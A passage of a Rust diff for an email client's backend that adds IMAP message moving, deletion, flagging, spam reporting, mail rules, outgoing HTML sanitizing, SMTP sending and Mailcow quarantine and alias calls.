+                acc.pinned_spki_sha256.clone(),
+            )
+            .await?;
+        }
+        moved_total += uids.len() as u32;
+        moved_ids.extend(items.into_iter().map(|(id, _)| id));
+    }
+
+    if !moved_ids.is_empty() {
+        store
+            .delete_local_messages(&moved_ids)
+            .map_err(|e| e.to_string())?;
+    }
+    Ok(moved_total)
+}
+
+/// Report message(s) as spam by moving them to the account's Junk/Spam IMAP folder
+/// (which triggers Mailcow Dovecot IMAPSieve automatic Rspamd `learn_spam` training!).
+pub async fn report_messages_as_spam(
+    account_id: String,
+    message_ids: Vec<String>,
+) -> Result<String, String> {
+    let store = get_store()?;
+    let folders = store.list_folders(&account_id).map_err(|e| e.to_string())?;
+    let junk_folder = folders
+        .iter()
+        .find(|f| f.role == "junk")
+        .or_else(|| {
+            folders.iter().find(|f| {
+                let l = f.imap_name.to_ascii_lowercase();
+                l.contains("junk") || l.contains("spam")
+            })
+        })
+        .map(|f| f.imap_name.clone())
+        .unwrap_or_else(|| "Junk".into());
+
+    let count = move_messages_to_folder(account_id, message_ids, junk_folder.clone()).await?;
+    Ok(format!(
+        "Reported {count} message(s) as spam and moved to {junk_folder}"
+    ))
+}
+
+/// Delete message(s) (moves to Trash folder, or permanently expunges if already in Trash).
+pub async fn delete_messages(
+    account_id: String,
+    message_ids: Vec<String>,
+) -> Result<u32, String> {
+    if message_ids.is_empty() {
+        return Ok(0);
+    }
+    let store = get_store()?;
+    let acc = store
+        .list_accounts()
+        .map_err(|e| e.to_string())?
+        .into_iter()
+        .find(|a| a.id == account_id)
+        .ok_or_else(|| "Account not found".to_owned())?;
+    let folders = store.list_folders(&account_id).map_err(|e| e.to_string())?;
+    let trash_folder = folders
+        .iter()
+        .find(|f| f.role == "trash")
+        .map(|f| f.imap_name.clone());
+
+    let grouped = group_messages_by_folder(&store, &message_ids)?;
+    let is_live = acc.has_oauth_tokens || acc.imap_host != "mail.example.com";
+    let imap_auth = if is_live {
+        Some(resolve_imap_and_smtp_auth(&store, &acc).await?.0)
+    } else {
+        None
+    };
+
+    let mut deleted_total = 0u32;
+    let mut deleted_ids = Vec::new();
+    for (src_folder, items) in grouped {
+        let uids: Vec<u32> = items.iter().map(|(_, u)| *u).collect();
+        if let Some(ref auth) = imap_auth {
+            imap::delete_messages_by_uid(
+                &acc.imap_host,
+                acc.imap_port,
+                &acc.username,
+                auth,
+                &src_folder,
+                trash_folder.as_deref(),
+                &uids,
+                acc.pinned_spki_sha256.clone(),
+            )
+            .await?;
+        }
+        deleted_total += uids.len() as u32;
+        deleted_ids.extend(items.into_iter().map(|(id, _)| id));
+    }
+
+    if !deleted_ids.is_empty() {
+        store
+            .delete_local_messages(&deleted_ids)
+            .map_err(|e| e.to_string())?;
+    }
+    Ok(deleted_total)
+}
+
+/// Update read (`\Seen`) and/or starred (`\Flagged`) flags on live IMAP and local SQLCipher.
+pub async fn set_messages_flags(
+    account_id: String,
+    message_ids: Vec<String>,
+    is_read: Option<bool>,
+    is_starred: Option<bool>,
+) -> Result<u32, String> {
+    if message_ids.is_empty() {
+        return Ok(0);
+    }
+    let store = get_store()?;
+    let acc = store
+        .list_accounts()
+        .map_err(|e| e.to_string())?
+        .into_iter()
+        .find(|a| a.id == account_id)
+        .ok_or_else(|| "Account not found".to_owned())?;
+
+    let grouped = group_messages_by_folder(&store, &message_ids)?;
+    let is_live = acc.has_oauth_tokens || acc.imap_host != "mail.example.com";
+    if is_live {
+        let (imap_auth, _) = resolve_imap_and_smtp_auth(&store, &acc).await?;
+        for (src_folder, items) in &grouped {
+            let uids: Vec<u32> = items.iter().map(|(_, u)| *u).collect();
+            imap::set_message_flags_by_uid(
+                &acc.imap_host,
+                acc.imap_port,
+                &acc.username,
+                &imap_auth,
+                src_folder,
+                &uids,
+                is_read,
+                is_starred,
+                acc.pinned_spki_sha256.clone(),
+            )
+            .await?;
+        }
+    }
+
+    store
+        .update_local_message_flags(&message_ids, is_read, is_starred)
+        .map_err(|e| e.to_string())?;
+    Ok(message_ids.len() as u32)
+}
+
+/// Create a new folder on the live IMAP server and persist it in local SQLCipher.
+pub async fn create_account_folder(
+    account_id: String,
+    folder_name: String,
+) -> Result<FolderDto, String> {
+    let clean = folder_name.trim().to_owned();
+    if clean.is_empty() {
+        return Err("Folder name cannot be empty".into());
+    }
+    let store = get_store()?;
+    let acc = store
+        .list_accounts()
+        .map_err(|e| e.to_string())?
+        .into_iter()
+        .find(|a| a.id == account_id)
+        .ok_or_else(|| "Account not found".to_owned())?;
+
+    let is_live = acc.has_oauth_tokens || acc.imap_host != "mail.example.com";
+    if is_live {
+        let (imap_auth, _) = resolve_imap_and_smtp_auth(&store, &acc).await?;
+        imap::create_imap_folder(
+            &acc.imap_host,
+            acc.imap_port,
+            &acc.username,
+            &imap_auth,
+            &clean,
+            acc.pinned_spki_sha256.clone(),
+        )
+        .await?;
+    }
+
+    let fid = format!("{account_id}:{clean}");
+    let display = clean.rsplit(['/', '.']).next().unwrap_or(&clean).to_owned();
+    store
+        .upsert_folder(&fid, &account_id, &clean, &display, "custom", 0, 0)
+        .map_err(|e| e.to_string())?;
+    Ok(FolderDto {
+        id: fid,
+        account_id,
+        imap_name: clean,
+        display_name: display,
+        role: "custom".into(),
+        unread_count: 0,
+        total_count: 0,
+    })
+}
+
+pub fn list_mail_rules(account_id: String) -> Result<Vec<MailRuleDto>, String> {
+    let store = get_store()?;
+    let rules = store.list_mail_rules(&account_id).map_err(|e| e.to_string())?;
+    Ok(rules.into_iter().map(Into::into).collect())
+}
+
+pub fn save_mail_rule(rule: MailRuleDto) -> Result<MailRuleDto, String> {
+    let store = get_store()?;
+    let id = if rule.id.trim().is_empty() {
+        Uuid::new_v4().to_string()
+    } else {
+        rule.id
+    };
+    let row = MailRuleRow {
+        id,
+        account_id: rule.account_id,
+        name: if rule.name.trim().is_empty() {
+            "Untitled Mail Rule".into()
+        } else {
+            rule.name.trim().to_owned()
+        },
+        enabled: rule.enabled,
+        match_from: rule.match_from.trim().to_owned(),
+        match_to: rule.match_to.trim().to_owned(),
+        match_subject: rule.match_subject.trim().to_owned(),
+        match_body: rule.match_body.trim().to_owned(),
+        only_with_attachments: rule.only_with_attachments,
+        action_move_folder: rule
+            .action_move_folder
+            .map(|s| s.trim().to_owned())
+            .filter(|s| !s.is_empty()),
+        action_mark_read: rule.action_mark_read,
+        action_star: rule.action_star,
+        action_mark_spam: rule.action_mark_spam,
+        action_delete: rule.action_delete,
+        priority: rule.priority,
+    };
+    store.upsert_mail_rule(&row).map_err(|e| e.to_string())?;
+    Ok(row.into())
+}
+
+pub fn delete_mail_rule(rule_id: String) -> Result<(), String> {
+    let store = get_store()?;
+    store.delete_mail_rule(&rule_id).map_err(|e| e.to_string())
+}
+
+/// Preview how many currently synced messages in `folder_imap_name` match `rule`.
+pub fn preview_mail_rule_matches(
+    account_id: String,
+    folder_imap_name: String,
+    rule: MailRuleDto,
+) -> Result<u32, String> {
+    let store = get_store()?;
+    let folder_id = format!("{account_id}:{folder_imap_name}");
+    let candidates = store
+        .list_rule_candidates_in_folder(&folder_id)
+        .map_err(|e| e.to_string())?;
+    let row = MailRuleRow {
+        id: rule.id,
+        account_id: rule.account_id,
+        name: rule.name,
+        enabled: true,
+        match_from: rule.match_from,
+        match_to: rule.match_to,
+        match_subject: rule.match_subject,
+        match_body: rule.match_body,
+        only_with_attachments: rule.only_with_attachments,
+        action_move_folder: rule.action_move_folder,
+        action_mark_read: rule.action_mark_read,
+        action_star: rule.action_star,
+        action_mark_spam: rule.action_mark_spam,
+        action_delete: rule.action_delete,
+        priority: rule.priority,
+    };
+    let count = candidates.iter().filter(|c| row.matches(c)).count() as u32;
+    Ok(count)
+}
+
+/// Execute a single mail rule against all matching messages in `folder_imap_name`
+/// (applying flags, moves, spam reports, or trash deletion on the live IMAP server & SQLCipher).
+pub async fn run_mail_rule_on_folder(
+    account_id: String,
+    folder_imap_name: String,
+    rule_id: String,
+) -> Result<RuleExecutionDto, String> {
+    let store = get_store()?;
+    let rule = store
+        .list_mail_rules(&account_id)
+        .map_err(|e| e.to_string())?
+        .into_iter()
+        .find(|r| r.id == rule_id)
+        .ok_or_else(|| "Mail rule not found".to_owned())?;
+    execute_rule_internal(&store, &account_id, &folder_imap_name, &rule).await
+}
+
+/// Execute ALL enabled mail rules for `account_id` against `folder_imap_name`.
+pub async fn run_all_mail_rules_on_folder(
+    account_id: String,
+    folder_imap_name: String,
+) -> Result<RuleExecutionDto, String> {
+    let store = get_store()?;
+    let rules: Vec<MailRuleRow> = store
+        .list_mail_rules(&account_id)
+        .map_err(|e| e.to_string())?
+        .into_iter()
+        .filter(|r| r.enabled)
+        .collect();
+    if rules.is_empty() {
+        return Ok(RuleExecutionDto {
+            matched_count: 0,
+            moved_count: 0,
+            flagged_count: 0,
+            summary: "No enabled rules for this account".into(),
+        });
+    }
+    let mut total_matched = 0u32;
+    let mut total_moved = 0u32;
+    let mut total_flagged = 0u32;
+    for r in &rules {
+        let res = execute_rule_internal(&store, &account_id, &folder_imap_name, r).await?;
+        total_matched += res.matched_count;
+        total_moved += res.moved_count;
+        total_flagged += res.flagged_count;
+    }
+    Ok(RuleExecutionDto {
+        matched_count: total_matched,
+        moved_count: total_moved,
+        flagged_count: total_flagged,
+        summary: format!(
+            "Ran {} rule(s) on {folder_imap_name}: {total_matched} matched, {total_moved} moved, {total_flagged} flagged",
+            rules.len()
+        ),
+    })
+}
+
+async fn execute_rule_internal(
+    store: &EncryptedStore,
+    account_id: &str,
+    folder_imap_name: &str,
+    rule: &MailRuleRow,
+) -> Result<RuleExecutionDto, String> {
+    let folder_id = format!("{account_id}:{folder_imap_name}");
+    let candidates = store
+        .list_rule_candidates_in_folder(&folder_id)
+        .map_err(|e| e.to_string())?;
+    let matched_ids: Vec<String> = candidates
+        .into_iter()
+        .filter(|c| rule.matches(c))
+        .map(|c| c.id)
+        .collect();
+
+    if matched_ids.is_empty() {
+        return Ok(RuleExecutionDto {
+            matched_count: 0,
+            moved_count: 0,
+            flagged_count: 0,
+            summary: format!("Rule \"{}\": 0 matches in {folder_imap_name}", rule.name),
+        });
+    }
+
+    let matched_count = matched_ids.len() as u32;
+    let mut flagged_count = 0u32;
+    let mut moved_count = 0u32;
+
+    if rule.action_mark_read || rule.action_star {
+        let seen = if rule.action_mark_read { Some(true) } else { None };
+        let star = if rule.action_star { Some(true) } else { None };
+        flagged_count = set_messages_flags(account_id.to_owned(), matched_ids.clone(), seen, star).await?;
+    }
+
+    if rule.action_mark_spam {
+        let _ = report_messages_as_spam(account_id.to_owned(), matched_ids.clone()).await?;
+        moved_count = matched_count;
+    } else if rule.action_delete {
+        moved_count = delete_messages(account_id.to_owned(), matched_ids.clone()).await?;
+    } else if let Some(ref target) = rule.action_move_folder {
+        if !target.eq_ignore_ascii_case(folder_imap_name) {
+            moved_count =
+                move_messages_to_folder(account_id.to_owned(), matched_ids.clone(), target.clone())
+                    .await?;
+        }
+    }
+
+    Ok(RuleExecutionDto {
+        matched_count,
+        moved_count,
+        flagged_count,
+        summary: format!(
+            "Rule \"{}\": {matched_count} matched, {moved_count} moved, {flagged_count} flagged",
+            rule.name
+        ),
+    })
+}
+
+/// Inspect a clicked link before launching an external browser (returns JSON `InspectedLink`).
+pub fn inspect_link_json(visible_text: String, raw_href: String) -> String {
+    let rep = core_security::links::inspect_link(&visible_text, &raw_href);
+    serde_json::to_string(&rep).unwrap_or_else(|_| "{}".into())
+}
+
+/// Sanitize outgoing rich HTML and return JSON (`sanitized_html`, `plain_text`, `safe_ast`)
+/// for the zero-WebView Composer Live Preview tab.
+pub fn preview_outgoing_html_json(raw_html: String) -> String {
+    let sanitized = sanitize_outgoing_html(&raw_html);
+    let plain = html_to_plain_fallback(&sanitized);
+    let ast = preview_safe_document(&sanitized);
+    serde_json::json!({
+        "sanitized_html": sanitized,
+        "plain_text": plain,
+        "safe_ast": ast,
+    })
+    .to_string()
+}
+
+/// Send an email through hardened Rust SMTPS/STARTTLS (`EHLO mailmaster.client`),
+/// supporting both Password/App Password and OAuth2 (`XOAUTH2`) accounts, Bcc, and
+/// RFC 2046 `multipart/alternative` rich HTML + plain-text fallback.
+pub async fn send_email_message(
+    account_id: String,
+    to_addresses: Vec<String>,
+    cc_addresses: Vec<String>,
+    bcc_addresses: Vec<String>,
+    subject: String,
+    body_plain: String,
+    body_html: Option<String>,
+) -> Result<String, String> {
+    let store = get_store()?;
+    let accounts = store.list_accounts().map_err(|e| e.to_string())?;
+    let acc = accounts
+        .into_iter()
+        .find(|a| a.id == account_id)
+        .ok_or_else(|| "Account not found".to_owned())?;
+    let (_, smtp_auth) = resolve_imap_and_smtp_auth(&store, &acc).await?;
+
+    let clean_html = body_html
+        .as_deref()
+        .map(sanitize_outgoing_html)
+        .filter(|h| !h.trim().is_empty());
+    let effective_plain = if body_plain.trim().is_empty() {
+        clean_html
+            .as_deref()
+            .map(html_to_plain_fallback)
+            .unwrap_or_default()
+    } else {
+        body_plain
+    };
+
+    let email = smtp::OutgoingEmail {
+        from_name: acc.display_name,
+        from_address: acc.email,
+        to_addresses,
+        cc_addresses,
+        bcc_addresses,
+        subject,
+        body_plain: effective_plain,
+        body_html: clean_html,
+    };
+    smtp::send_email(
+        &acc.smtp_host,
+        acc.smtp_port,
+        &acc.smtp_tls_mode,
+        &acc.username,
+        &smtp_auth,
+        &email,
+    )
+    .await
+}
+
+/// List Mailcow Quarantine items (JSON array) using the account's sealed Mailcow API key.
+pub async fn mailcow_list_quarantine_json(account_id: String) -> Result<String, String> {
+    let client = build_mailcow_client(&account_id)?;
+    let items = client.list_quarantine().await.map_err(|e| e.to_string())?;
+    serde_json::to_string(&items).map_err(|e| e.to_string())
+}
+
+/// Release or delete quarantined Mailcow items.
+pub async fn mailcow_quarantine_action(
+    account_id: String,
+    ids: Vec<String>,
+    action: String,
+) -> Result<String, String> {
+    let client = build_mailcow_client(&account_id)?;
+    client
+        .quarantine_action(&ids, &action)
+        .await
+        .map_err(|e| e.to_string())
+}
+
+/// Fetch Mailcow Rspamd history logs (JSON array).
+pub async fn mailcow_rspamd_history_json(account_id: String, count: u32) -> Result<String, String> {
+    let client = build_mailcow_client(&account_id)?;
+    let logs = client
+        .get_rspamd_history(count as usize)
+        .await
+        .map_err(|e| e.to_string())?;
+    serde_json::to_string(&logs).map_err(|e| e.to_string())
+}
+
+/// List Mailcow aliases (JSON array).
+pub async fn mailcow_list_aliases_json(account_id: String) -> Result<String, String> {
+    let client = build_mailcow_client(&account_id)?;
+    let aliases = client.list_aliases().await.map_err(|e| e.to_string())?;
+    serde_json::to_string(&aliases).map_err(|e| e.to_string())
+}
+
+/// Create a temporary Mailcow `spamalias` address.
+pub async fn mailcow_create_temp_alias(
+    account_id: String,
+    domain: String,
+    validity_hours: u32,
+) -> Result<String, String> {
+    let store = get_store()?;
+    let acc = store
+        .list_accounts()
+        .map_err(|e| e.to_string())?
+        .into_iter()
+        .find(|a| a.id == account_id)
+        .ok_or_else(|| "Account not found".to_owned())?;
+    let client = build_mailcow_client(&account_id)?;
+    client
+        .create_temp_alias(&acc.email, &domain, validity_hours)
+        .await
+        .map_err(|e| e.to_string())
+}
+
+fn build_mailcow_client(account_id: &str) -> Result<MailcowApiClient, String> {
+    let store = get_store()?;
+    let acc = store
+        .list_accounts()
+        .map_err(|e| e.to_string())?
+        .into_iter()
+        .find(|a| a.id == account_id)
+        .ok_or_else(|| "Account not found".to_owned())?;
+    let base_url = acc
+        .mailcow_base_url
+        .ok_or_else(|| "This account is not configured with a Mailcow Base URL".to_owned())?;
+    let api_key = store
+        .get_mailcow_api_key(account_id)
+        .map_err(|e| e.to_string())?
+        .ok_or_else(|| "No Mailcow API key saved for this account (add a scoped API key in Account Settings)".to_owned())?;
+    MailcowApiClient::new(&base_url, &api_key).map_err(|e| e.to_string())
+}
